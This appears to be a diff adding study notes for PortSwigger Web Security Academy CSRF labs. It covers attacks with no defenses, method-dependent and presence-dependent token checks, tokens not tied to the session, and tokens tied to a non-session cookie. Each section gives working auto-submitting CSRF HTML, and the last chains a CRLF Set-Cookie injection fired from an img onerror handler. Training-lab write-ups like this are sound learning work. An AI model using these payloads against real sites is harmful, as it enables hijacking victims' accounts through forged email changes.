@@ -1,0 +1,113 @@
+## CSRF vulnerability with no defenses
+
+This is the prototypical showcase of CSRF in practise, no deffenses to bypass, just pure principle. Let's use 
+
+```html
+<body>
+Hello, world!
+
+
+<form id="form-elem" action="https://0a9000cb04bc5cd880000304004000df.web-security-academy.net/my-account/change-email" method="POST">
+<input type="hidden" name="email" value="victim@email.hack">
+</form>
+
+<script>
+const form = document.getElementById("form-elem")
+form.submit()
+</script>
+</body>
+```
+
+## CSRF where token validation depends on request method
+
+If the intended way of endpoint usage is via POST - form submit with CSRF token - we can try if GET achieves the same thing, perhaps ignoring the CSRF token.
+
+```html
+<body>
+<iframe src="https://0a6d002304fd9049815ade650036003d.web-security-academy.net/my-account/change-email?email=victim@email.hack"></iframe>
+</body>
+```
+
+## CSRF where token validation depends on the CSRF token being present
+
+This means when the CSRF token is included it gets checked properly, thus covering our CSRF attack, however when it's omitted from the request it's ignored and the validation passes.
+
+```html
+<body>
+Hello, world!
+
+
+<form id="form-elem" action="https://0a9000cb04bc5cd880000304004000df.web-security-academy.net/my-account/change-email" method="POST">
+<input type="hidden" name="email" value="victim@email.hack">
+</form>
+
+<script>
+const form = document.getElementById("form-elem")
+form.submit()
+</script>
+</body>
+```
+
+## CSRF where token is not tied to user session
+
+This type of defense bypass happens when application knows of currently distributed CSRF tokens which haven't been used and checks for those, however, the application doesn't tie these tokens down to the user's session. 
+
+This makes a following bypass possible:
+1. Jump into a fresh change email form,
+2. Grab its CSRF token (e.g. "ja3K3tIpqGKDYtn3zxpotOYhfMpzLbTi"),
+3. Craft CSRF Payload using the extracted CSRF token
+4. Delived payload to victim, using our valid CSRF token.
+
+```html
+<body>
+Hello, world!
+
+<form action="https://0ac1006003ef2105808a0d2300d400d9.web-security-academy.net/my-account/change-email
+" method="POST">
+  <input type="hidden" name="email" value="target@hacked.email">
+  <input type="hidden" name="csrf" value="ja3K3tIpqGKDYtn3zxpotOYhfMpzLbTi">
+</form>
+
+<script>
+document.forms[0].submit();
+</script>
+</body>
+```
+
+## CSRF where token is tied to non-session cookie
+
+There is a situation that can happen whenever a CSRF token isn't tied directly to user's session cookie and only to another cookie used for CSRF token validation which is disconnected from session. This can happen whenever both functionalities are handled by different frameworks etc. When this is true AND there is a possibility to set cookies on victim's side then it's likely possible to achieve CSRF in a following fashion:
+
+*To Reiterate*, this attack requires a way to *set cookie on victim's side*
+
+1. Jump into a fresh change email form,
+2. Grab the CSRF token, in this case r72bWbBAG32S5o4E0Rf9xiGVAs7prt5h,
+3. Notice a `csrfKey` cookie jZEM3Nshf4cbIgepO1ZVqxyMmWjAiMLJ, after testing the two it's possible to notice that exactly these two pieces of data are tied,
+4. To set the cookie there's a vulnerability planted in the search bar, which upon "/?search=random+search" responds with `Set-Cookie: LastSearch=<search term>` header, which is possible to inject
+5. Craft an injection to use the vulnerability, `/?search=test%0d%0aSet-Cookie:%20csrfKey=jZEM3Nshf4cbIgepO1ZVqxyMmWjAiMLJ%3b%20SameSite=None`
+6. Craft a CSRF payload, utilizing img's src="" GET usage to respond with the Set-Cookie header from "4.", use its onerror to submit the form.
+
+```html
+<body>
+Hello, world!
+
+<form id="form-elem" action="https://0a1700d404adfd4e824c513200dc005d.web-security-academy.net/my-account/change-email" method="POST">
+<input type="hidden" name="email" value="victim@email.hack">
+<input type="hidden" name="csrf" value="r72bWbBAG32S5o4E0Rf9xiGVAs7prt5h">
+</form>
+
+<img src="https://0a1700d404adfd4e824c513200dc005d.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=jZEM3Nshf4cbIgepO1ZVqxyMmWjAiMLJ%3b%20SameSite=None" onerror="document.forms[0].submit()">
+</body>
+```
+
+Common Real-World ways the Set-Cookie happens:
+1. CRLF / response splitting _(this is the case here)_
+Inject/Manipulate a vulnerable `Set-Cookie` header
+2. Subdomain cookie control
+evil.example.com sets cookie for .example.com
+3. Misconfigured CORS + credentials
+Sometimes lets attacker influence cookies
+4. Open redirect chains (less common)
+Combined with header injection
+
+
